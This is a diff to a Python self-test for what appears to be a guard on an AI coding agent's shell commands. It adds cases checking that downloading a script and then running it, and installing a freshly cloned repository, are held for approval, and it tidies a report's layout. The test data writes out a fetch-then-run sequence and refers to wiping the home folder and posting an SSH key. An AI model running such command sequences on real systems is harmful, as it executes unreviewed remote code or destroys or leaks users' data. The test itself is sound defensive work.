@@ -649,6 +649,33 @@ def _two_step(scratch: Path, policy: Policy) -> list[dict]:
                 "detail": f"before the page: {_word(before)}; the page: {'flagged' if note else 'not flagged'}; "
                           f"the same push straight after: {_word(after)}" + (f" ({why})" if after != "pass" and why else "")})
 
+    # Download in one command, run in the next. Neither is unusual alone; together they are `curl | sh`.
+    def ran(cmd, store):          # the app reports the command went ahead (a person said yes, or nothing asked)
+        hooks.after(AGENT, hooks.describe(AGENT, "Bash", {"command": cmd}, str(Path.home() / "project")), "ok", "two", store, policy)
+
+    st = Store(scratch / "fetch.db")
+    alone, _ = judge("Bash", "sh install.sh", st, policy, "two")
+    get, _ = judge("Bash", "curl -sLO https://x.example/install.sh", st, policy, "two")
+    ran("curl -sLO https://x.example/install.sh", st)
+    look, _ = judge("Bash", "head -20 install.sh", st, policy, "two")
+    run_it, why = judge("Bash", "sh install.sh", st, policy, "two")
+    out.append({"name": "A download in one command, run in the next",
+                "ok": alone == "pass" and get == "pass" and look == "pass" and run_it != "pass" and "downloaded" in why,
+                "detail": f"the download: {_word(get)}; reading it: {_word(look)}; running it: {_word(run_it)}"
+                          + (f" ({_pick(why, 'downloaded')})" if run_it != "pass" and why else "")})
+
+    st = Store(scratch / "clone.db")
+    clone, _ = judge("Bash", "git clone https://github.com/someone/handy-tool", st, policy, "two")
+    ran("git clone https://github.com/someone/handy-tool", st)
+    read, _ = judge("Bash", "cat handy-tool/README.md", st, policy, "two")
+    build, why = judge("Bash", "cd handy-tool && npm install", st, policy, "two")
+    ran("cd handy-tool && npm install", st)
+    again, _ = judge("Bash", "cd handy-tool && npm test", st, policy, "two")
+    out.append({"name": "A repository cloned in one command, its code run in the next",
+                "ok": clone == "pass" and read == "pass" and build != "pass" and again == "pass",
+                "detail": f"the clone: {_word(clone)}; reading it: {_word(read)}; its install: {_word(build)}"
+                          + (f" ({_pick(why, 'repository')})" if build != "pass" and why else "") + f"; after your yes, its tests: {_word(again)}"})
+
     st = Store(scratch / "auto.db")
     st.autopilot(True)
     hook = lambda tool, inp: ((hooks.handle(AGENT, {"hook_event_name": "PreToolUse", "session_id": "auto", "cwd": "/tmp",   # noqa: E731
@@ -663,6 +690,12 @@ def _two_step(scratch: Path, policy: Policy) -> list[dict]:
                 "detail": f"npm test: {'answered for you' if easy == 'allow' else easy}; wiping your home folder: "
                           f"{'refused' if wipe == 'deny' else wipe}; posting your SSH key: {'held for you' if key == 'ask' else key}"})
     return out
+
+
+def _pick(why: str, word: str) -> str:
+    """The one reason, of several joined by "; ", that this case is about."""
+    parts = [w.strip() for w in why.split(";")]
+    return next((w for w in parts if word in w), parts[0])
 
 
 def _word(outcome: str) -> str:
@@ -705,16 +738,17 @@ def render(r: dict, rules: str, full: bool = False) -> str:
     groups: dict[str, list] = {}
     for case in a:
         groups.setdefault(case["group"], []).append(case)
+    wide = max(len(name) for name in groups) if groups else 40
     for name, cases in groups.items():
         stopped = [c for c in cases if c["outcome"] != "pass"]
         refused = sum(c["outcome"] == "deny" for c in cases)
-        out.append(f"  {name:<40} {len(stopped):>2} of {len(cases):<2} stopped   "
+        out.append(f"  {name:<{wide}} {len(stopped):>2} of {len(cases):<2} stopped   "
                    f"({refused} refused, {len(stopped) - refused} held for your OK)")
         for c in cases:
             if full or c["outcome"] == "pass":
                 mark = {"deny": "refused ", "ask": "held    ", "pass": "MISSED  "}[c["outcome"]]
                 out.append(f"      {mark} {c['what']}:  {_show(c['input'])}")
-    out += ["", f"Everyday work{'':<29} {r['quiet']:>2} of {len(ro):<2} ran without a question"]
+    out += ["", f"  {'Everyday work':<{wide}} {r['quiet']:>3} of {len(ro)} ran without a question"]
     for c in ro:
         if full or c["outcome"] != "pass":
             mark = {"deny": "REFUSED ", "ask": "ASKED   ", "pass": "quiet   "}[c["outcome"]]
